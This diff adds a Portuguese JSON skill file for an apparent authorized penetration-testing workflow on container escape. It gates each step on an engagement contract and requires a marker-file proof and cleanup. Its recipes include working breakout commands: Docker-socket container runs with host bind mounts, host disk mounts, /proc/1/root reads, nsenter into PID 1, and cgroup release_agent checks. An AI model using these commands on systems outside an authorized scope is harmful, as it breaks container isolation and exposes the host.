@@ -1,0 +1,197 @@
+{
+  "skill": "container-escape",
+  "group": "operations",
+  "routed_by": "artifact",
+  "signals": [
+    "shell-em-conteiner"
+  ],
+  "tier": "padrao",
+  "phase": "pos-acesso",
+  "gates": [
+    {
+      "contract_field": "Técnicas permitidas",
+      "applies_when": "Para qualquer técnica de fuga (passo 6)",
+      "on_missing": "Só enumeração (passos 2 e 3); nenhuma técnica dispara"
+    },
+    {
+      "contract_field": "Contato de deconfliction",
+      "applies_when": "Antes de qualquer técnica do passo 6",
+      "on_missing": "Não dispare; registre a hipótese"
+    },
+    {
+      "contract_field": "Persistência e modificações",
+      "applies_when": "Para técnica que cria contêiner, monta dispositivo ou grava arquivo",
+      "on_missing": "Fique nas técnicas só de leitura e registre a lacuna"
+    },
+    {
+      "contract_field": "Limite de taxa",
+      "applies_when": "Para disparar técnicas que tocam o runtime ou o host",
+      "on_missing": "Uma tentativa por técnica e parada ao primeiro sinal de instabilidade"
+    }
+  ],
+  "recipes": [
+    {
+      "name": "É contêiner? ambiente e raiz",
+      "when": "Passo 2",
+      "cmd": "ls -la /.dockerenv /run/.containerenv 2>/dev/null\ncat /proc/1/cgroup /proc/self/cgroup\ngrep -E 'docker|kubepods|containerd|crio|libpod' /proc/1/cgroup\n# origem da raiz: overlay é a raiz de contêiner (e de outros ambientes), ver a seção 3\nawk '{for(i=7;i<=NF;i++) if($i==\"-\"){ if($5==\"/\") print $(i+1), $(i+2); break}}' /proc/self/mountinfo",
+      "rate_param": "",
+      "produces": "Sinais de contêiner e origem da raiz"
+    },
+    {
+      "name": "Capacidades e seccomp",
+      "when": "Passo 3",
+      "cmd": "grep -E '^(CapEff|CapBnd|Seccomp|NoNewPrivs):' /proc/self/status\n# decodifique o valor de CapEff (hexadecimal); capsh pode não existir no contêiner\ncapsh --decode=VALOR_CAPEFF",
+      "rate_param": "",
+      "produces": "CapEff/CapBnd decodificados, modo seccomp"
+    },
+    {
+      "name": "Montagens e sockets do runtime",
+      "when": "Passo 3",
+      "cmd": "# ponto de montagem, raiz dentro do sistema de arquivos de origem, tipo e origem\nawk '{for(i=7;i<=NF;i++) if($i==\"-\"){print $5, $4, $(i+1), $(i+2); break}}' /proc/self/mountinfo\n# só as montagens cuja origem é dispositivo de bloco (candidatas a volume ou bind do nó)\nawk '{for(i=7;i<=NF;i++) if($i==\"-\"){ if($(i+2) ~ /^\\/dev\\//) print $5, $(i+1), $(i+2); break}}' /proc/self/mountinfo\n# sockets de runtime nos diretórios usuais, sem descer além de dois níveis\nfind /run /var/run -maxdepth 2 -type s 2>/dev/null",
+      "rate_param": "",
+      "produces": "Montagens de bloco e sockets de runtime"
+    },
+    {
+      "name": "Dispositivos do host",
+      "when": "Passo 3",
+      "cmd": "ls /dev | head -50\ncat /proc/partitions",
+      "rate_param": "",
+      "produces": "Discos em /dev e partições"
+    },
+    {
+      "name": "PID 1 e namespaces",
+      "when": "Passo 3",
+      "cmd": "cat /proc/1/comm\nls /proc | grep -cE '^[0-9]+$'\nreadlink /proc/1/ns/mnt /proc/self/ns/mnt /proc/1/ns/pid /proc/self/ns/pid",
+      "rate_param": "",
+      "produces": "init do nó e namespaces compartilhados"
+    },
+    {
+      "name": "cgroup e kernel",
+      "when": "Passo 3",
+      "cmd": "# tipo cgroup (v1, com controladores) ou cgroup2, e se a montagem é rw ou ro\ngrep -E ' - cgroup2? ' /proc/self/mountinfo\nuname -r",
+      "rate_param": "",
+      "produces": "Tipo de cgroup e versão do kernel"
+    },
+    {
+      "name": "Controle: marcador ausente no contêiner",
+      "when": "Passo 5",
+      "cmd": "ls -l MARCADOR\n# esperado: No such file or directory",
+      "rate_param": "",
+      "produces": "Prova de que o marcador não existe no contêiner"
+    },
+    {
+      "name": "Socket do runtime: leitura",
+      "when": "Passo 6; ramo socket",
+      "cmd": "SOCK=/run/docker.sock   # o caminho achado na enumeração\n# leitura: o daemon responde e quais imagens já existem (sem baixar nenhuma)\ndocker -H unix://$SOCK version --format '{{.Server.Version}}'\ndocker -H unix://$SOCK image ls --format '{{.Repository}}:{{.Tag}}'\n# sem cliente docker no contêiner e sem item que autorize levar ferramenta: só a leitura da API\ncurl --unix-socket $SOCK http://localhost/version",
+      "rate_param": "",
+      "produces": "Versão do daemon e imagens locais"
+    },
+    {
+      "name": "Socket do runtime: contêiner de prova",
+      "when": "Passo 6; gate das regras 3-6",
+      "cmd": "SOCK=/run/docker.sock\ndocker -H unix://$SOCK run --rm --pull=never --network none --read-only --name prova-ID \\\n  --mount type=bind,source=DIR_MARCADOR,target=/prova,readonly IMAGEM_LOCAL cat /prova/NOME_DO_MARCADOR",
+      "rate_param": "",
+      "produces": "Marcador do host lido por contêiner de prova"
+    },
+    {
+      "name": "Socket do runtime: remoção",
+      "when": "Passo 8",
+      "cmd": "SOCK=/run/docker.sock\ndocker -H unix://$SOCK rm -f prova-ID\ndocker -H unix://$SOCK ps -a --filter name=prova-ID --format '{{.Names}}'\n# esperado: vazio",
+      "rate_param": "",
+      "produces": "Contêiner de prova removido e conferido"
+    },
+    {
+      "name": "Montagem de dispositivo do host",
+      "when": "Passo 6; ramo dispositivo",
+      "cmd": "mkdir /tmp/prova-host\nmount -o ro /dev/DISCO_NOMEADO /tmp/prova-host\ncat /tmp/prova-host/CAMINHO_RELATIVO_DO_MARCADOR",
+      "rate_param": "",
+      "produces": "Marcador lido do disco do host montado ro"
+    },
+    {
+      "name": "Desmontagem do dispositivo",
+      "when": "Passo 8",
+      "cmd": "umount /tmp/prova-host && rmdir /tmp/prova-host\ngrep -c prova-host /proc/self/mountinfo\n# esperado: 0",
+      "rate_param": "",
+      "produces": "Dispositivo desmontado e conferido"
+    },
+    {
+      "name": "Leitura pela raiz do PID 1",
+      "when": "Passo 6; ramo namespace de PID",
+      "cmd": "# leitura pela raiz do processo 1, sem entrar em namespace\ncat /proc/1/root/CAMINHO_RELATIVO_DO_MARCADOR",
+      "rate_param": "",
+      "produces": "Marcador lido via /proc/1/root"
+    },
+    {
+      "name": "Entrada no namespace de montagem do PID 1",
+      "when": "Passo 6; ramo namespace de PID",
+      "cmd": "# entra no namespace de montagem do processo 1 só para ler o marcador\nnsenter --target 1 --mount -- cat MARCADOR",
+      "rate_param": "",
+      "produces": "Marcador lido por nsenter"
+    },
+    {
+      "name": "Leitura por montagem do host existente",
+      "when": "Passo 6; ramo montagem do host",
+      "cmd": "cat /PONTO_DE_MONTAGEM/CAMINHO_RELATIVO_DO_MARCADOR",
+      "rate_param": "",
+      "produces": "Marcador lido na montagem do nó"
+    },
+    {
+      "name": "cgroup v1: pré-condição release_agent",
+      "when": "Passo 6; ramo cgroup v1",
+      "cmd": "grep -E ' - cgroup ' /proc/self/mountinfo\nfind /sys/fs/cgroup -maxdepth 2 -name release_agent 2>/dev/null",
+      "rate_param": "",
+      "produces": "Montagem cgroup v1 gravável e release_agent (só leitura)"
+    }
+  ],
+  "finding": {
+    "emits": true,
+    "reviewer_requires": "A leitura do marcador nominal no sistema de arquivos do host, pela técnica do ramo, com o controle (marcador ausente na raiz do contêiner) mostrado antes, o comando exato e a entrada de limpeza. Capacidade presente sozinha é `suspeita`. Falsos positivos: /.dockerenv sem condição de fuga, capacidade só no conjunto limite, disco sem permissão de montar, socket negado ao usuário, montagem que é só volume do contêiner, arquivo já presente na imagem, versão de kernel sem disparo. Marcador lido sem o controle ou sem prova de ser do host é `em validação`; sem a entrada de limpeza, a escrita fica `inconclusiva`. Reexecuta só a enumeração e a leitura por montagem já existente."
+  },
+  "exit": "Entrada de enumeração ou o motivo de não fazê-la; cada ramo com veredito e estado, com controle, comando exato e saída recortada; tudo que foi criado (contêiner, diretório, montagem) removido e conferido, pendência na tabela de alterações e comunicada; toda afirmação de comportamento com fonte e data. Pedido parcial: a enumeração da condição pedida e o veredito. Saia antes em condição de parada, instabilidade, nó compartilhado ou quando o próximo passo exigiria técnica fora do contrato.",
+  "next": [
+    {
+      "when": "Sem contêiner, ou só elevação dentro do host ou do contêiner, sem limite a cruzar",
+      "skill": "privesc-linux"
+    },
+    {
+      "when": "Token de conta de serviço, RBAC, API do cluster ou admissão de pod a avaliar",
+      "skill": "kubernetes-pentest"
+    },
+    {
+      "when": "Metadata do nó ou papel de nuvem a avaliar",
+      "skill": "cloud-pentest"
+    },
+    {
+      "when": "Host provado, impacto, credenciais ou lateral a avaliar",
+      "skill": "post-exploitation"
+    },
+    {
+      "when": "Kernel ou runtime com versão a levar a CVE",
+      "skill": "cve-watch"
+    },
+    {
+      "when": "Achado confirmado, evidência e limpeza feitas",
+      "skill": "report-retest"
+    },
+    {
+      "when": "Nenhum vetor, ou próximo passo incerto",
+      "skill": "progression"
+    }
+  ],
+  "manual": {
+    "path": "SKILL.md",
+    "sections": [
+      "Quando usar e quando não usar",
+      "Entrada exigida",
+      "Fluxo de decisão",
+      "Regras e limites",
+      "O que o revisor exige",
+      "Procedimento: o que decide",
+      "Critério de saída",
+      "Próxima skill",
+      "Recursos",
+      "Referências"
+    ]
+  },
+  "sha256_skill": "88f2fced2b82fe416a20c840caa59412b2cc0ab02d715966ef2615a8b8bc951a"
+}
